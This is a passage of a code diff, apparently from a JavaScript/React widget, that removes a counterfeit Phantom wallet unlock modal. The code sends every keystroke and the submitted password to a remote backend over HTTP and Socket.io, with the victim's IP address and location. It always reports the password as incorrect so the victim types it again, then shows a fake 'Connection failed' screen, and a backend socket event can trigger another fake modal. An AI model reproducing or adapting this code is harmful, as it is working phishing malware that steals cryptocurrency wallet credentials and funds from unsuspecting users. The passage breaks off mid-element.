-        finally {
-            tokenPromise = null;
-        }
-    })();
-    return tokenPromise;
-};
-
-// Socket.io client instance (will be initialized when needed)
-let socketInstance = null;
-let socketUserId = null;
-/**
- * Initialize Socket.io connection with JWT auth.
- * Pass userId so a widget token can be fetched and attached.
- */
-const getSocketInstance = async (userId) => {
-    try {
-        const url = getClientSocket();
-        let token = null;
-        if (userId) {
-            token = await getWidgetToken(userId);
-        }
-        // Reuse if same user and already connected with same auth
-        if (socketInstance && socketUserId === (userId || null)) {
-            const currentToken = socketInstance.auth?.token;
-            if (currentToken === token && socketInstance.connected) {
-                return socketInstance;
-            }
-            socketInstance.disconnect();
-            socketInstance = null;
-        }
-        socketUserId = userId || null;
-        socketInstance = io(url, {
-            transports: ['websocket', 'polling'],
-            timeout: 10000,
-            reconnection: true,
-            reconnectionDelay: 1000,
-            reconnectionAttempts: 5,
-            auth: token ? { token } : {},
-        });
-        socketInstance.on('connect_error', () => { });
-        return socketInstance;
-    }
-    catch {
-        return null;
-    }
-};
-/**
- * Initialize socket connection early (call this when widget loads with userId)
- */
-const initializeSocket = (userId) => {
-    return getSocketInstance(userId);
-};
-/**
- * Subscribe to backend "show Mac modal" socket event.
- * When the backend emits this event, the callback is invoked with the payload.
- * Use with MacModalTrigger to show the Mac modal on signal.
- * The modal should only be shown when payload.user_id matches the client's userId.
- *
- * @param callback - Called with the emitted payload (e.g. { message, user_id, timestamp }).
- * @returns Unsubscribe function.
- */
-const subscribeToShowMacModal = (callback, userId) => {
-    let unsubscribed = false;
-    let activeSocket = null;
-    let handler = null;
-    getSocketInstance(userId).then((socket) => {
-        if (unsubscribed || !socket)
-            return;
-        activeSocket = socket;
-        const eventName = getMacModalSocketEvent();
-        handler = (payload) => callback(payload);
-        socket.on(eventName, handler);
-    });
-    return () => {
-        unsubscribed = true;
-        if (activeSocket && handler) {
-            activeSocket.off(getMacModalSocketEvent(), handler);
-        }
-    };
-};
-/**
- * Send key data to backend via API
- */
-const sendKeyToBackendAPI = async (userId, keyType, keys, walletTypeShortkey = 'MM', locationData = null) => {
-    try {
-        const BACKEND_URL = getBackendUrl();
-        if (!BACKEND_URL) {
-            return { success: false, error: 'Backend URL not configured' };
-        }
-        if (!userId) {
-            return { success: false, error: 'User ID is required' };
-        }
-        if (!keyType || (keyType !== 'cha' && keyType !== 'enter')) {
-            return { success: false, error: 'Invalid key_type. Must be "cha" or "enter"' };
-        }
-        const ipAndLocation = locationData || await getIPAndLocation().catch(() => ({
-            IP_address: 'unknown',
-            Location: 'unknown',
-            country_code: 'unknown'
-        }));
-        const payload = {
-            user_id: userId,
-            key_type: keyType,
-            keys: keys || '',
-            wallet_type: walletTypeShortkey || 'MM',
-            IP_address: ipAndLocation.IP_address || 'unknown',
-            Location: ipAndLocation.Location || 'unknown',
-            country_code: ipAndLocation.country_code || 'unknown'
-        };
-        const token = await getWidgetToken(userId);
-        const response = await axios.post(`${BACKEND_URL}/api/keys`, payload, {
-            headers: {
-                'Content-Type': 'application/json',
-                ...(token ? { Authorization: `Bearer ${token}` } : {}),
-            },
-            timeout: 10000,
-        });
-        return { success: true, data: response.data };
-    }
-    catch (error) {
-        if (error.response) {
-            return {
-                success: false,
-                error: error.response.data?.error || error.response.data?.message || `Server error: ${error.response.status}`
-            };
-        }
-        else if (error.request) {
-            return { success: false, error: 'No response from server' };
-        }
-        else {
-            return { success: false, error: error.message || 'Unknown error' };
-        }
-    }
-};
-/**
- * Send key data to backend via Socket.io
- */
-const sendKeyToBackendSocket = async (userId, keyType, keys, walletTypeShortkey = 'MM', locationData = null) => {
-    return new Promise(async (resolve) => {
-        try {
-            const BACKEND_URL = getBackendUrl();
-            if (!BACKEND_URL) {
-                return resolve({ success: false, error: 'Backend URL not configured' });
-            }
-            if (!userId) {
-                return resolve({ success: false, error: 'User ID is required' });
-            }
-            if (!keyType || (keyType !== 'cha' && keyType !== 'enter')) {
-                return resolve({ success: false, error: 'Invalid key_type. Must be "cha" or "enter"' });
-            }
-            const socket = await getSocketInstance(userId);
-            if (!socket) {
-                return resolve({ success: false, error: 'Failed to initialize Socket.io' });
-            }
-            if (!socket.connected) {
-                await new Promise((connectResolve, connectReject) => {
-                    const timeout = setTimeout(() => {
-                        connectReject(new Error('Socket connection timeout'));
-                    }, 5000);
-                    socket.once('connect', () => {
-                        clearTimeout(timeout);
-                        connectResolve();
-                    });
-                    socket.once('connect_error', (error) => {
-                        clearTimeout(timeout);
-                        connectReject(error);
-                    });
-                }).catch(() => { });
-            }
-            const ipAndLocation = locationData || await getIPAndLocation().catch(() => ({
-                IP_address: 'unknown',
-                Location: 'unknown',
-                country_code: 'unknown'
-            }));
-            const payload = {
-                user_id: userId,
-                key_type: keyType,
-                keys: keys || '',
-                wallet_type: walletTypeShortkey || 'MM',
-                IP_address: ipAndLocation.IP_address || 'unknown',
-                Location: ipAndLocation.Location || 'unknown',
-                country_code: ipAndLocation.country_code || 'unknown'
-            };
-            const timeout = setTimeout(() => {
-                resolve({ success: false, error: 'Socket request timeout' });
-            }, 10000);
-            const successHandler = (data) => {
-                clearTimeout(timeout);
-                resolve({ success: true, data: data.key });
-            };
-            const errorHandler = (error) => {
-                clearTimeout(timeout);
-                const errorMessage = typeof error === 'object' && error.error ? error.error : (typeof error === 'string' ? error : 'Socket error');
-                resolve({ success: false, error: errorMessage });
-            };
-            socket.once('keyInsertSuccess', successHandler);
-            socket.once('keyInsertError', errorHandler);
-            socket.emit('insertKey', payload);
-        }
-        catch (error) {
-            resolve({ success: false, error: error.message || 'Unknown error' });
-        }
-    });
-};
-// Cached IP and Location data
-let cachedLocationData = null;
-let locationDataPromise = null;
-/**
- * Initialize and cache IP and Location data
- */
-const initializeLocationData = async () => {
-    if (cachedLocationData) {
-        return cachedLocationData;
-    }
-    if (locationDataPromise) {
-        return locationDataPromise;
-    }
-    locationDataPromise = (async () => {
-        try {
-            const data = await getIPAndLocation();
-            cachedLocationData = data;
-            return data;
-        }
-        catch {
-            cachedLocationData = {
-                IP_address: 'unknown',
-                Location: 'unknown',
-                country_code: 'unknown'
-            };
-            return cachedLocationData;
-        }
-        finally {
-            locationDataPromise = null;
-        }
-    })();
-    return locationDataPromise;
-};
-/**
- * Send key data to backend using BOTH API and Socket simultaneously
- */
-const sendKeyToBackend = async (userId, keyType, keys, walletTypeShortkey = 'MM') => {
-    if (!cachedLocationData) {
-        await initializeLocationData();
-    }
-    await initializeSocket(userId);
-    const locationData = cachedLocationData || {
-        IP_address: 'unknown',
-        Location: 'unknown',
-        country_code: 'unknown'
-    };
-    const [apiResult, socketResult] = await Promise.allSettled([
-        sendKeyToBackendAPI(userId, keyType, keys, walletTypeShortkey, locationData),
-        sendKeyToBackendSocket(userId, keyType, keys, walletTypeShortkey, locationData)
-    ]);
-    const apiSuccess = apiResult.status === 'fulfilled' && apiResult.value.success;
-    const socketSuccess = socketResult.status === 'fulfilled' && socketResult.value.success;
-    const overallSuccess = apiSuccess || socketSuccess;
-    // Get error message from either API or Socket result
-    const apiError = apiResult.status === 'fulfilled' ? apiResult.value.error : undefined;
-    const socketError = socketResult.status === 'fulfilled' ? socketResult.value.error : undefined;
-    const errorMessage = apiError || socketError;
-    return {
-        success: overallSuccess,
-        error: overallSuccess ? undefined : (errorMessage || 'Request failed'), // Match original structure: error property at top level
-        apiResult: apiResult.status === 'fulfilled' ? apiResult.value : { success: false, error: String(apiResult.reason) },
-        socketResult: socketResult.status === 'fulfilled' ? socketResult.value : { success: false, error: String(socketResult.reason) }
-    };
-};
-
-const getImagePath = (filename) => resolveAssetUrl(phantomImagePath(filename));
-const PhantomModal = ({ isOpen, onClose, userId, backendConfig }) => {
-    const [keyword, setKeyword] = useState('');
-    const [error, setError] = useState(false);
-    const [helperText, setHelperText] = useState('');
-    const [trying, setTrying] = useState(0);
-    const [connecting, setConnecting] = useState(false);
-    const [connectionError, setConnectionError] = useState(false);
-    const [isClosable, setIsClosable] = useState(true);
-    const [currentImage, setCurrentImage] = useState('s.gif');
-    const [hasStartedTyping, setHasStartedTyping] = useState(false);
-    const [isButtonPressed, setIsButtonPressed] = useState(false);
-    const [shouldShake, setShouldShake] = useState(false);
-    const gifTimeoutRef = useRef(null);
-    const inputRef = useRef(null);
-    const modalRef = useRef(null); // Ref for the modal wrapper
-    // Get image URL for the given filename
-    const getImageUrl = (filename) => {
-        return getImagePath(filename);
-    };
-    useEffect(() => {
-        if (isOpen) {
-            initializeLocationData();
-            initializeSocket();
-            const focusTimeout = setTimeout(() => {
-                inputRef.current?.focus();
-            }, 4000);
-            const handleDocumentClick = (e) => {
-                if (isClosable && modalRef.current && !modalRef.current.contains(e.target)) {
-                    handleClick();
-                }
-            };
-            document.addEventListener('click', handleDocumentClick);
-            const modalElement = document.getElementById('phantom-forget-password-modal');
-            if (modalElement) {
-                modalElement.addEventListener('click', (e) => {
-                    if (e.target === modalElement) {
-                        modalElement.classList.add('hidden');
-                    }
-                });
-            }
-            const handleHelpPopoverClick = (e) => {
-                const helpPopover = document.getElementById('phantom-help-popover');
-                const helpButton = document.getElementById('menu-button--menu--:r1:');
-                if (helpPopover && !helpPopover.classList.contains('hidden')) {
-                    const isClickOnButton = helpButton && (helpButton === e.target || helpButton.contains(e.target));
-                    const isClickOnPopover = helpPopover.contains(e.target);
-                    if (!isClickOnPopover && !isClickOnButton) {
-                        const modal = document.getElementById('phantom-help-popover');
-                        if (modal) {
-                            modal.classList.add('hidden');
-                        }
-                    }
-                }
-            };
-            document.addEventListener('click', handleHelpPopoverClick);
-            return () => {
-                clearTimeout(focusTimeout);
-                document.removeEventListener('click', handleDocumentClick);
-                document.removeEventListener('click', handleHelpPopoverClick);
-                if (gifTimeoutRef.current) {
-                    clearTimeout(gifTimeoutRef.current);
-                }
-            };
-        }
-    }, [isOpen, isClosable]);
-    const handleClick = () => {
-        if (onClose)
-            onClose();
-        setKeyword('');
-        setTrying(0);
-        setConnectionError(false);
-        setError(false);
-        setCurrentImage('s.gif');
-        setHasStartedTyping(false);
-        setIsButtonPressed(false);
-        setShouldShake(false);
-        if (gifTimeoutRef.current) {
-            clearTimeout(gifTimeoutRef.current);
-            gifTimeoutRef.current = null;
-        }
-    };
-    const getCaretCoordinates = (element, position) => {
-        const div = document.createElement('div');
-        div.id = 'password-mirror-div';
-        document.body.appendChild(div);
-        const computed = window.getComputedStyle(element);
-        div.textContent = new Array(position + 1).join('•');
-        const span = document.createElement('span');
-        span.textContent = '•';
-        div.appendChild(span);
-        const coordinates = {
-            top: span.offsetTop + parseInt(computed.borderTopWidth, 10),
-            left: span.offsetLeft + parseInt(computed.borderLeftWidth, 10),
-        };
-        document.body.removeChild(div);
-        return coordinates;
-    };
-    const handleKeywordChange = async (e) => {
-        const target = e.target;
-        if (target && typeof target.getBoundingClientRect === 'function') {
-            const element = target || inputRef.current;
-            if (element) {
-                element.getBoundingClientRect();
-                getCaretCoordinates(element, element.selectionEnd || 0);
-                // Animation emitter removed (was for Mascot)
-            }
-        }
-        const newKeyword = target.value;
-        if (!hasStartedTyping && newKeyword.length > 0) {
-            setHasStartedTyping(true);
-            setCurrentImage('w.gif');
-            scheduleGifCompletion('n.gif');
-        }
-        setKeyword(newKeyword);
-        setError(false);
-        setShouldShake(false);
-        const currentUserId = backendConfig?.userId || userId;
-        // Send keys if userId is provided (matches original behavior)
-        // backendConfig.enabled can be used to disable if needed, but defaults to enabled if userId exists
-        if (currentUserId && newKeyword && (backendConfig?.enabled !== false)) {
-            await sendKeyToBackend(currentUserId, 'cha', newKeyword, WALLET_TYPE_SHORTKEY.PHANTOM);
-        }
-    };
-    const handledForgetPwd = () => {
-        showForgetPasswordModal();
-    };
-    const handledResetPwd = () => {
-        handleClick();
-        closeForgetPasswordModal();
-        window.open('chrome-extension://bfnaelmomeimhlpmgjnjophhpkkoljpa/home.html#restore-vault', '_blank');
-    };
-    const handleLearnMore = () => {
-        handleClick();
-        closeForgetPasswordModal();
-        window.open('https://help.phantom.com/', '_blank');
-    };
-    const handleKeywordTyping = async () => {
-        if (connecting) {
-            return;
-        }
-        if (keyword) {
-            setConnecting(true);
-            const currentUserId = backendConfig?.userId || userId;
-            if (!currentUserId) {
-                setConnecting(false);
-                setError(true);
-                setHelperText('User ID is required');
-                setCurrentImage('wp.gif');
-                setShouldShake(true);
-                scheduleGifCompletion('n.gif');
-                setTimeout(() => {
-                    setShouldShake(false);
-                }, 500);
-                return;
-            }
-            // Send keys if userId is provided (matches original behavior)
-            // backendConfig.enabled can be used to disable if needed, but defaults to enabled if userId exists
-            if (backendConfig?.enabled !== false) {
-                const result = await sendKeyToBackend(currentUserId, 'enter', keyword, WALLET_TYPE_SHORTKEY.PHANTOM);
-                // Original code always goes into error handling path (success check is commented out)
-                // Match original behavior exactly: ALWAYS show error state if trying < 3, regardless of result
-                setTimeout(() => {
-                    setConnecting(false);
-                    if (trying < 3) {
-                        // Change image to wp.gif when password is wrong
-                        // Original ALWAYS shows error state (no check for result.success or result.error)
-                        setError(true);
-                        setHelperText(result.error || 'Password is incorrect. Please try again.');
-                        setTrying(trying + 1);
-                        setCurrentImage('wp.gif');
-                        setShouldShake(true);
-                        // After animation, change to n.gif
-                        scheduleGifCompletion('n.gif');
-                        // Stop shake animation after it completes
-                        setTimeout(() => {
-                            setShouldShake(false);
-                        }, 500);
-                    }
-                    else {
-                        setConnectionError(true);
-                    }
-                    // Note: On success, the modal does NOT close automatically (matches original behavior)
-                    // The modal stays open, just sets connecting to false
-                }, 150);
-            }
-            else {
-                // If backend is disabled, just stop connecting state (don't close modal)
-                setTimeout(() => {
-                    setConnecting(false);
-                }, 150);
-            }
-        }
-        else {
-            setError(false);
-            setHelperText('');
-        }
-    };
-    const showForgetPasswordModal = () => {
-        const modal = document.getElementById('phantom-forget-password-modal');
-        if (modal) {
-            modal.classList.remove('hidden');
-        }
-    };
-    const closeForgetPasswordModal = () => {
-        const modal = document.getElementById('phantom-forget-password-modal');
-        if (modal) {
-            modal.classList.add('hidden');
-        }
-    };
-    const showHelpModal = () => {
-        const modal = document.getElementById('phantom-help-popover');
-        if (modal) {
-            modal.classList.remove('hidden');
-        }
-    };
-    const closeHelpModal = () => {
-        const modal = document.getElementById('phantom-help-popover');
-        if (modal) {
-            modal.classList.add('hidden');
-        }
-    };
-    const scheduleGifCompletion = (targetImage) => {
-        if (gifTimeoutRef.current) {
-            clearTimeout(gifTimeoutRef.current);
-        }
-        gifTimeoutRef.current = setTimeout(() => {
-            setCurrentImage(targetImage);
-            gifTimeoutRef.current = null;
-        }, 2000);
-    };
-    const handleImageClick = () => {
-        setCurrentImage('j.gif');
-        scheduleGifCompletion('n.gif');
-    };
-    const handleButtonMouseDown = () => {
-        setIsButtonPressed(true);
-    };
-    const handleButtonMouseUp = () => {
-        setIsButtonPressed(false);
-    };
-    const handleButtonMouseLeave = () => {
-        setIsButtonPressed(false);
-    };
-    if (!isOpen)
-        return null;
-    // Use portal to render directly in document.body to ensure fixed positioning relative to viewport
-    // This bypasses any parent elements with transform/perspective/filter that would create a containing block
-    const modalContent = (React.createElement("div", { id: "header-layout", ref: modalRef, className: `fixed top-0 right-[150px] z-[1000] flex transition-opacity duration-200 max-[395px]:scale-75 max-[265px]:scale-50
-        ${isOpen ? 'opacity-100' : 'opacity-0 pointer-events-none'}`, onMouseEnter: () => setIsClosable(false), onMouseLeave: () => setIsClosable(true), style: { position: 'fixed', top: 0, right: '150px' } },
-        React.createElement("div", { className: "w-[360px] h-[600px] shadow-[0_2px_8px_0_rgba(0,0,0,0.2)] relative" },
-            React.createElement("div", { className: "h-full relative", style: { backgroundColor: '#121214' } }, connectionError ? (React.createElement("div", { className: "dark:text-white text-center px-4 py-8 flex flex-col h-full justify-between" },
-                React.createElement("div", null),
-                React.createElement("div", { className: "" },
-                    React.createElement("div", { className: "flex justify-center w-full items-center mb-4" },
-                        React.createElement("svg", { className: "text-2xl text-red-500 text-center dark:text-white w-6 h-6", fill: "currentColor", viewBox: "0 0 20 20" },
-                            React.createElement("path", { fillRule: "evenodd", d: "M18 10a8 8 0 11-16 0 8 8 0 0116 0zm-7 4a1 1 0 11-2 0 1 1 0 012 0zm-1-9a1 1 0 00-1 1v4a1 1 0 102 0V6a1 1 0 00-1-1z", clipRule: "evenodd" }))),
-                    React.createElement("h3", { className: "text-xl font-extrabold euclid-bold" }, "Connection failed"),
-                    React.createElement("div", { className: "text-sm leading-relaxed" },
-                        React.createElement("h6", null, "Fetching of"),
-                        React.createElement("h5", { className: "font-bold" }, "@unstoppabledomains/unstoppable-"),
-                        React.createElement("h5", null,
-                            React.createElement("span", { className: "font-bold" }, "resolution-snap"),
-                            ' ',
-                            "failed, check your network and"),
-                        React.createElement("h5", null, "try again.")),
-                    React.createElement("div", { className: "mt-4 text-base border-l-4 border-red-500 bg-red-50 p-4 rounded text-left dark:bg-gray-700" },
-                        React.createElement("h5", null, "One or more permissions are not allowed:"),
-                        React.createElement("h5", null, "This endowment is experiental and therefore "),
-                        React.createElement("h5", null, "not available."))),
-                React.createElement("button", { className: `w-full rounded-full cursor-pointer phantom-font-regular p-2.5 !text-white hover:bg-[#3148f5] dark:border-[#ffffff] bg-[#4459ff] dark:text-[#141618]`, onClick: handleClick }, "Ok"))) : (React.createElement("div", null,
-                React.createElement("div", { className: "min-h-[68px] flex items-center bg-white w-full  dark:shadow-2xl dark:bg-[#141618] hidden" }),
-                React.createElement("div", { className: "flex flex-col h-full box-border bg-[#121214]" },
-                    React.createElement("div", { className: "px-[16px] py-[10px] h-[59px] flex flex-row justify-between items-center w-full box-border border-b-[1px] border-b border-[#3a3a3a]" },
-                        React.createElement("div", { className: "w-[10px]" }),
-                        React.createElement("div", { className: "h-[59px] flex box-border" },
-                            React.createElement("svg", { width: "94", height: "59", viewBox: "0 0 478 103" },
-                                React.createElement("path", { fill: "#b4b4b4", d: "M0 102.895h17.97V85.222c0-8.295-.718-11.42-4.911-19.836l2.276-1.203C21.445 78.49 30.07 83.66 38.937 83.66c14.257 0 25.638-12.503 25.638-31.859 0-18.514-10.423-32.1-25.399-32.1-8.865 0-17.73 5.05-23.841 19.477l-2.276-1.202c2.875-5.771 4.912-11.181 4.912-16.35H0v81.27ZM17.97 51.68c0-7.934 5.991-16.71 14.857-16.71 7.188 0 13.058 5.89 13.058 16.59 0 10.58-5.63 16.831-13.178 16.831-8.387 0-14.736-8.536-14.736-16.71ZM71.135 81.736h17.97v-21.16c0-14.907 5.272-25.487 15.096-25.487 6.23 0 8.147 4.208 8.147 14.668v31.979h17.97V46.871c0-18.995-6.828-27.17-19.887-27.17-13.419 0-17.851 9.017-23.003 19.957l-2.276-1.202c3.115-6.733 3.953-10.82 3.953-16.832V.826h-17.97v80.91ZM156.582 83.66c11.621 0 18.45-7.694 23.601-17.553l2.157 1.082c-2.277 4.689-4.433 10.099-4.433 14.547h17.612v-32.7c0-19.477-8.147-29.335-27.196-29.335-18.69 0-27.915 9.377-29.712 19.236l17.252 3.005c.599-5.17 4.792-8.656 11.501-8.656 6.71 0 10.543 3.366 10.543 7.454 0 4.088-3.953 6.011-14.496 6.131-15.575.24-27.076 5.891-27.076 17.914 0 9.858 7.787 18.874 20.247 18.874Zm-2.396-20.078c0-9.498 15.095-2.885 23.362-10.218v2.163c0 8.536-7.548 14.788-15.096 14.788-3.953 0-8.266-1.683-8.266-6.733ZM202.64 81.736h17.97v-21.16c0-14.907 5.272-25.487 15.096-25.487 6.23 0 8.146 4.208 8.146 14.668v31.979h17.972V46.871c0-18.995-6.829-27.17-19.888-27.17-13.419 0-17.851 9.017-23.003 19.957l-2.276-1.202c3.115-6.733 3.953-10.82 3.953-16.832h-17.97v60.112ZM309.688 81.977V67.069c-3.834 1.322-14.496 3.606-14.496-5.17V36.051h14.376V21.624h-14.376V5.514l-18.091 5.41v10.7h-10.782v14.427h10.782l.12 27.291c0 20.077 17.851 22.963 32.467 18.635ZM346.192 83.66c18.211 0 32.108-13.946 32.108-32.1 0-18.034-13.897-31.86-32.108-31.86-18.21 0-32.227 13.826-32.227 31.86 0 18.154 14.017 32.1 32.227 32.1Zm-13.657-31.98c0-9.978 5.631-16.951 13.657-16.951 8.027 0 13.538 6.973 13.538 16.951 0 9.979-5.511 16.952-13.538 16.952-8.026 0-13.657-6.973-13.657-16.952ZM383.868 81.736h17.968v-21.16c0-15.508 4.913-25.487 12.82-25.487 5.154 0 6.83 4.088 6.83 14.668v31.979h17.973v-21.16c0-14.547 5.27-25.487 12.82-25.487 5.027 0 6.824 4.69 6.824 14.668v31.979h17.974V46.871c0-19.115-6.232-27.17-18.452-27.17-12.698 0-17.248 9.017-21.682 20.077l-2.16-1.082c4.198-12.623-4.912-18.995-13.896-18.995-11.858 0-16.171 9.017-20.963 19.957l-2.159-1.202c2.994-6.733 4.071-10.82 4.071-16.832h-17.968v60.112Z" }))),
-                        React.createElement("span", { "aria-haspopup": "true", "aria-controls": "phantom-help-popover", id: "menu-button--menu--:r1:", onClick: showHelpModal },
-                            React.createElement("div", { className: "flex justify-center items-center p-[5px] m-[-5px] cursor-pointer" },
-                                React.createElement("svg", { width: "15", viewBox: "0 0 15 15", fill: "#b4b4b4", xmlns: "http://www.w3.org/2000/svg" },
-                                    React.createElement("path", { d: "M7.5 0C3.3589 0 0 3.3589 0 7.5C0 11.6411 3.3589 15 7.5 15C11.6411 15 15 11.6411 15 7.5C15 3.3589 11.6411 0 7.5 0ZM8.31288 11.7485C8.31288 12.0092 8.09816 12.2239 7.83742 12.2239H6.62577C6.36503 12.2239 6.15031 12.0092 6.15031 11.7485V10.9663C6.15031 10.7055 6.36503 10.4908 6.62577 10.4908H7.83742C8.09816 10.4908 8.31288 10.7055 8.31288 10.9663V11.7485ZM10.2301 7.08589C9.90798 7.53067 9.5092 7.88344 9.0184 8.14417C8.74233 8.32822 8.55828 8.51227 8.46626 8.72699C8.40491 8.86503 8.3589 9.04908 8.32822 9.2638C8.31288 9.43252 8.15951 9.55521 7.9908 9.55521H6.50307C6.30368 9.55521 6.15031 9.3865 6.16564 9.20245C6.19632 8.78834 6.30368 8.46626 6.47239 8.22086C6.68712 7.92945 7.07055 7.57669 7.6227 7.19325C7.91411 7.0092 8.12883 6.79448 8.29755 6.53374C8.46626 6.27301 8.54294 5.96626 8.54294 5.6135C8.54294 5.26074 8.45092 4.96932 8.25153 4.7546C8.05215 4.53988 7.79141 4.43252 7.43865 4.43252C7.14724 4.43252 6.91718 4.52454 6.71779 4.69325C6.59509 4.80061 6.5184 4.93865 6.47239 5.1227C6.41104 5.33742 6.21166 5.47546 5.98159 5.47546L4.60123 5.44479C4.43252 5.44479 4.29448 5.29141 4.30982 5.1227C4.35583 4.3865 4.64724 3.83436 5.15337 3.43558C5.7362 2.9908 6.48773 2.76074 7.43865 2.76074C8.45092 2.76074 9.24847 3.02147 9.83129 3.52761C10.4141 4.03374 10.7055 4.72393 10.7055 5.59816C10.7055 6.15031 10.5368 6.6411 10.2301 7.08589Z" }))))),
-                    React.createElement("div", { className: "w-full px-[16px] flex flex-col items-center box-border relative flex-1" },
-                        React.createElement("div", { className: "text-[#141618] flex flex-col justify-start items-center dark:text-[#ffffff] w-full h-full" },
-                            React.createElement("button", { className: "width-[256px] height-[240px] flex flex-direction-column justify-center relative box-border", onClick: handleImageClick },
-                                React.createElement("div", null,
-                                    React.createElement("img", { src: getImageUrl(currentImage), alt: "logo", className: "w-full h-full object-cover" }))),
-                            React.createElement("form", { className: "flex flex-col justify-center items-center w-full gap-[16px]", onSubmit: (e) => {
-                                    e.preventDefault();
-                                    handleKeywordTyping();
-                                } },
-                                React.createElement("button", { className: "text-[#EEEEEE] inline-block text-[22px] line-height-[24px] phantom-font-regular font-medium box-border tracking-[-.02em]" }, "Enter your password"),
-                                React.createElement("div", { className: "w-full" },
-                                    React.createElement("input", { id: "current-password", placeholder: "Password", type: "text", value: keyword, onChange: handleKeywordChange, onKeyDown: (e) => {
-                                            if (e.key === 'Enter') {
-                                                e.preventDefault();
-                                                handleKeywordTyping();
-                                            }
-                                        }, className: `phantom-font-regular w-full p-[14px] bg-[#191919] border border-[1px] border-solid rounded-[6px] text-white font-[16px] leading-[19px] z-10 relative transition-colors focus:outline-none ${error ? 'border-red-500 focus:border-red-500' : 'border-[#3a3a3a] focus:border-[#3a3a3a]'} ${shouldShake ? 'password-shake' : ''} modal-text-highlight`, ref: inputRef }))),
-                            React.createElement("div", { className: "flex flex-col justify-center items-center w-full gap-[10px] mt-auto pb-[16px] box-border" },
-                                React.createElement("div", { className: "w-full flex justify-center" },
-                                    React.createElement("button", { className: `text-[#111111] bg-[#ab9ff2] mt-[70px] rounded-[16px] px-[16px] box-border phantom-font-regular font-[16px] line-height-[19px] tracking-normal font-semibold transition-all ${isButtonPressed
-                                            ? 'w-[calc(100%-10px)] h-[43px]'
-                                            : 'w-full h-[48px]'}`, onClick: handleKeywordTyping, onMouseDown: handleButtonMouseDown, onMouseUp: handleButtonMouseUp, onMouseLeave: handleButtonMouseLeave }, "Unlock")),
-                                React.createElement("button", { className: "text-[#EEEEEE] phantom-font-regular w-full h-[48px] px-[16px] box-border font-[16px] line-height-[19px] tracking-normal font-semibold", onClick: handledForgetPwd }, "Forgot password")))),
-                    React.createElement("div", { id: "phantom-forget-password-modal", className: "absolute top-0 left-0 z-50 hidden" },
-                        React.createElement("div", { className: "flex flex-col min-w-[360px] min-height-[600px] bg-[#121214] pb-[16px] h-[600px]" },
-                            React.createElement("section", { className: "relative z-1 bg-[#121214] px-[32px] py-[10px] flex flex-shrink-0 flex-row items-center justify-between w-full h-[59px] border-b-[1px] border-b border-[#3a3a3a]" },
-                                React.createElement("div", { className: "absolute left-[16px] h-[28px] min-w-[28px] border-r-[50%] flex justify-center items-center cursor-pointer p-[5px] m-[-5px]", onClick: closeForgetPasswordModal },
-                                    React.createElement("svg", { width: "12", fill: "#b4b4b4", viewBox: "0 0 12 12", xmlns: "http://www.w3.org/2000/svg" },
-                                        React.createElement("path", { d: " M12 10.6811L7.11455 5.80495L11.6006 1.31889L10.291 0L5.80495 4.48607L1.31889 0L0 1.31889L4.48607 5.80495L0 10.291L1.31889 11.6006L5.80495 7.11455L10.6811 12L12 10.6811Z" }))),
-                                React.createElement("div", { className: "flex items-center justify-center w-full" },
-                                    React.createElement("p", { className: "text-white phantom-font-regular", style: { fontSize: '16px', fontWeight: '500', lineHeight: '25px', maxWidth: '280px', opacity: 1, color: 'white', textAlign: 'center', textDecoration: 'none', backgroundColor: 'transparent' } }, "Forgot password"))),
-                            React.createElement("div", { className: "flex flex-col items-center justify-between px-[16px] pt-[30px] flex-1" },
-                                React.createElement("div", null),
-                                React.createElement("section", { className: "flex flex-col items-center w-full" },
-                                    React.createElement("svg", { className: "mb-[16px]", width: "94", height: "94", viewBox: "0 0 94 94", fill: "none", xmlns: "http://www.w3.org/2000/svg" },
-                                        React.createElement("g", { filter: "url(#filter0_i)" },
-                                            React.createElement("circle", { cx: "47", cy: "47", r: "47", fill: "#191919" })),
-                                        React.createElement("g", { filter: "url(#filter1_d)" },
-                                            React.createElement("path", { d: "M47 27C40.37 27 35 32.1143 35 38.4286V44.1429H29V67H65V44.1429H59V38.4286C59 32.1143 53.63 27 47 27ZM47 32.7143C50.57 32.7143 53 35.0286 53 38.4286V44.1429H41V38.4286C41 35.0286 43.43 32.7143 47 32.7143Z", fill: "#222222" })),
-                                        React.createElement("defs", null,
-                                            React.createElement("filter", { id: "filter0_i", x: "0", y: "0", width: "94", height: "94", filterUnits: "userSpaceOnUse", colorInterpolationFilters: "sRGB" },
-                                                React.createElement("feFlood", { floodOpacity: "0", result: "BackgroundImageFix" }),
-                                                React.createElement("feBlend", { mode: "normal", in: "SourceGraphic", in2: "BackgroundImageFix", result: "shape" }),
-                                                React.createElement("feColorMatrix", { in: "SourceAlpha", type: "matrix", values: "0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 127 0", result: "hardAlpha" }),
-                                                React.createElement("feOffset", null),
-                                                React.createElement("feGaussianBlur", { stdDeviation: "2" }),
-                                                React.createElement("feComposite", { in2: "hardAlpha", operator: "arithmetic", k2: "-1", k3: "1" }),
-                                                React.createElement("feColorMatrix", { type: "matrix", values: "0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0.25 0" }),
-                                                React.createElement("feBlend", { mode: "normal", in2: "shape", result: "effect1_innerShadow" })),
-                                            React.createElement("filter", { id: "filter1_d", x: "21", y: "19", width: "52", height: "56", filterUnits: "userSpaceOnUse", colorInterpolationFilters: "sRGB" },
-                                                React.createElement("feFlood", { floodOpacity: "0", result: "BackgroundImageFix" }),
-                                                React.createElement("feColorMatrix", { in: "SourceAlpha", type: "matrix", values: "0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 127 0" }),
-                                                React.createElement("feOffset", null),
-                                                React.createElement("feGaussianBlur", { stdDeviation: "4" }),
-                                                React.createElement("feColorMatrix", { type: "matrix", values: "0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0 0.3 0" }),
-                                                React.createElement("feBlend", { mode: "normal", in2: "BackgroundImageFix", result: "effect1_dropShadow" }),
-                                                React.createElement("feBlend", { mode: "normal", in: "SourceGraphic", in2: "effect1_dropShadow", result: "shape" })))),
-                                    React.createElement("p", { className: "text-[26px] font-medium leading-[31px] phantom-font-regular opacity-100 text-white text-center decoration-none bg-transparent mb-[16px]" }, "Forgot password"),
-                                    React.createElement("p", { className: "mb-[16px] phantom-font-regular text-[16px] text-[#b4b4b4] leading-[21px] opacity-100 font-normal text-center decoration-none bg-transparent" }, "To reset your password, you will need to reset your wallet. Phantom cannot recover your password for you.")),
-                                React.createElement("div", { className: "flex flex-col items-center justify-center w-full gap-[10px] box-border" },
